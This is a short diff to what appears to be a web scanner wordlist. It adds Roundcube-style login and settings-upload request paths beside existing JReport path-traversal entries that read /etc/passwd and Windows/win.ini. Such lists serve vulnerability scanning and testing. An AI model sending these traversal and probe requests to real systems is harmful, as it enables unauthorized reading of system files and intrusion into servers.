@@ -79,3 +79,5 @@
 
 /jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
 /jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
+/?_task=login
+/?_task=settings&_action=upload-display&_from=timezone&_file=rcmfile1
